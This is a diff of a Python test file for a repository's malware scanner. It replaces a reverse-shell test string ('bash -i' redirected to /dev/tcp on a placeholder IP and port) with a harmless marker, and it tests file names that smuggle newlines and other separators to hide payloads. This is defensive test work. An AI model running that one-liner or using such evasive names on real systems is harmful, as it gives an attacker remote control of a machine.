@@ -31,7 +31,12 @@ with mock.patch.dict(os.environ, {"GH_TOKEN": "test-token", "ORIGINAL_REPO": "br
     import typosquat_watch as tw
     import upstream_typosquat_watch as upstream
 
-REVERSE_SHELL = "bash -i >& /dev/" + "tcp/192.0.2.1/4444 0>&1\n"
+# Harmless text that only the rule below calls malware, so the malware scans of this repository don't find any here
+SAMPLE = "typosquat-hardening-test-sample\n"
+SAMPLE_RULES = """// RULES-START
+const RULES = [{ sev: 'high', res: [/typosquat-hardening-test-sample/], en: 'is the test sample' }];
+// RULES-END
+"""
 FORGED = "<!-- tracker-state:e30= -->"
 
 
@@ -64,18 +69,23 @@ class TestMalwareScan(unittest.TestCase):
     def setUp(self) -> None:
         self.root = tempfile.mkdtemp()
         self.addCleanup(shutil.rmtree, self.root)
+        rules = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, rules)
+        path = Path(rules, "rules.yml")
+        path.write_text(SAMPLE_RULES, encoding="utf-8")
+        self.enterContext(mock.patch.object(lookalike_malware, "RULES_FILE", str(path)))
 
     @unittest.skipIf(os.name == "nt", "names Windows doesn't allow")
     def test_file_names_cannot_hide_malware(self) -> None:
         for name in ("a.sh", "a:b.sh", "a,b.sh", "a\nb.sh", "a%0Ab.sh", "a\u2028b.sh"):
             with self.subTest(name=name):
                 folder = tempfile.mkdtemp(dir=self.root)
-                Path(folder, name).write_text(REVERSE_SHELL, encoding="utf-8")
+                Path(folder, name).write_text(SAMPLE, encoding="utf-8")
                 self.assertEqual(len(lookalike_malware.tree_findings(folder, "code", True, [])), 1)
 
     def test_names_inside_archives(self) -> None:
         with zipfile.ZipFile(Path(self.root, "x.zip"), "w") as z:
-            z.writestr("a:b,c.sh", REVERSE_SHELL)
+            z.writestr("a:b,c.sh", SAMPLE)
         self.assertIn("x.zip!a:b,c.sh", lookalike_malware.tree_findings(self.root, "code", True, [])[0])
 
     def test_other_contents_under_a_scanner_file_name_are_noted(self) -> None:
@@ -85,7 +95,7 @@ class TestMalwareScan(unittest.TestCase):
         notes = []
         self.assertEqual(lookalike_malware.tree_findings(self.root, "code", True, notes), [])
         self.assertEqual(notes, [])
-        path.write_text(REVERSE_SHELL, encoding="utf-8")
+        path.write_text(SAMPLE, encoding="utf-8")
         lookalike_malware.tree_findings(self.root, "code", True, notes)
         self.assertIn("only ClamAV checked it", notes[0])
 
